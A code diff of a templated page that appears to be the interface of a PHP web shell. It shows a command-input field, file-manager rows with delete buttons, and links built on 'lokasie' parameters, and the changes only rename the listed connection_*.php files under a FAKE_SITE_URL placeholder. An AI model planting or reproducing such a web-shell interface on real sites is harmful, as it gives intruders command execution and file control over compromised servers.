@@ -729,7 +729,7 @@ Command : <input type=text name=komend class=up style=cursor:pointer;border-colo
 <button type=submit class=btf name=pilih value=hapus><i class="fa fa-trash" style=color:#fff></i></button>
 </form></center></td>
 <tr>
-<td><i class="fa fa-file-o" style=color:#d6d4ce></i> <a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?lokasie=/sites/<?php echo FAKE_SITE_URL; ?>/www/connection_bitsecu-premium.net.php&amp;loknya=/sites/<?php echo FAKE_SITE_URL; ?>/www">connection_bitsecu-premium.net.php</a></td>
+<td><i class="fa fa-file-o" style=color:#d6d4ce></i> <a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?lokasie=/sites/<?php echo FAKE_SITE_URL; ?>/www/connection_ruche_miel.php&amp;loknya=/sites/<?php echo FAKE_SITE_URL; ?>/www">connection_ruche_miel.php</a></td>
 <td><center>18.789 KB</center></td>
 <td><center>February 22 2024 11:23:26</center></td>
 <td><center>root / ftpaccess</center></td>
@@ -743,7 +743,7 @@ Command : <input type=text name=komend class=up style=cursor:pointer;border-colo
 <button type=submit class=btf name=pilih value=hapus><i class="fa fa-trash" style=color:#fff></i></button>
 </form></center></td>
 <tr>
-<td><i class="fa fa-file-o" style=color:#d6d4ce></i> <a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?lokasie=/sites/<?php echo FAKE_SITE_URL; ?>/www/connection_bitsecu.net.php&amp;loknya=/sites/<?php echo FAKE_SITE_URL; ?>/www">connection_bitsecu.net.php</a></td>
+<td><i class="fa fa-file-o" style=color:#d6d4ce></i> <a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?lokasie=/sites/<?php echo FAKE_SITE_URL; ?>/www/connection_miizix.php&amp;loknya=/sites/<?php echo FAKE_SITE_URL; ?>/www">connection_miizix.php</a></td>
 <td><center>18.706 KB</center></td>
 <td><center>November 15 2023 14:58:38</center></td>
 <td><center>root / ftpaccess</center></td>
@@ -757,7 +757,7 @@ Command : <input type=text name=komend class=up style=cursor:pointer;border-colo
 <button type=submit class=btf name=pilih value=hapus><i class="fa fa-trash" style=color:#fff></i></button>
 </form></center></td>
 <tr>
-<td><i class="fa fa-file-o" style=color:#d6d4ce></i> <a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?lokasie=/sites/<?php echo FAKE_SITE_URL; ?>/www/connection_bitsecupremium.net.php&amp;loknya=/sites/<?php echo FAKE_SITE_URL; ?>/www">connection_bitsecupremium.net.php</a></td>
+<td><i class="fa fa-file-o" style=color:#d6d4ce></i> <a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?lokasie=/sites/<?php echo FAKE_SITE_URL; ?>/www/connection_yoloxx.php&amp;loknya=/sites/<?php echo FAKE_SITE_URL; ?>/www">connection_yoloxx.php</a></td>
 <td><center>18.714 KB</center></td>
 <td><center>February 15 2024 09:34:53</center></td>
 <td><center>root / ftpaccess</center></td>
@@ -785,7 +785,7 @@ Command : <input type=text name=komend class=up style=cursor:pointer;border-colo
 <button type=submit class=btf name=pilih value=hapus><i class="fa fa-trash" style=color:#fff></i></button>
 </form></center></td>
 <tr>
-<td><i class="fa fa-file-o" style=color:#d6d4ce></i> <a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?lokasie=/sites/<?php echo FAKE_SITE_URL; ?>/www/connection_premiumvip-spot.com.php&amp;loknya=/sites/<?php echo FAKE_SITE_URL; ?>/www">connection_premiumvip-spot.com.php</a></td>
+<td><i class="fa fa-file-o" style=color:#d6d4ce></i> <a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?lokasie=/sites/<?php echo FAKE_SITE_URL; ?>/www/connection_m7cryptic.php&amp;loknya=/sites/<?php echo FAKE_SITE_URL; ?>/www">connection_m7cryptic.php</a></td>
 <td><center>17.108 KB</center></td>
 <td><center>September 23 2024 10:26:52</center></td>
 <td><center>root / ftpaccess</center></td>
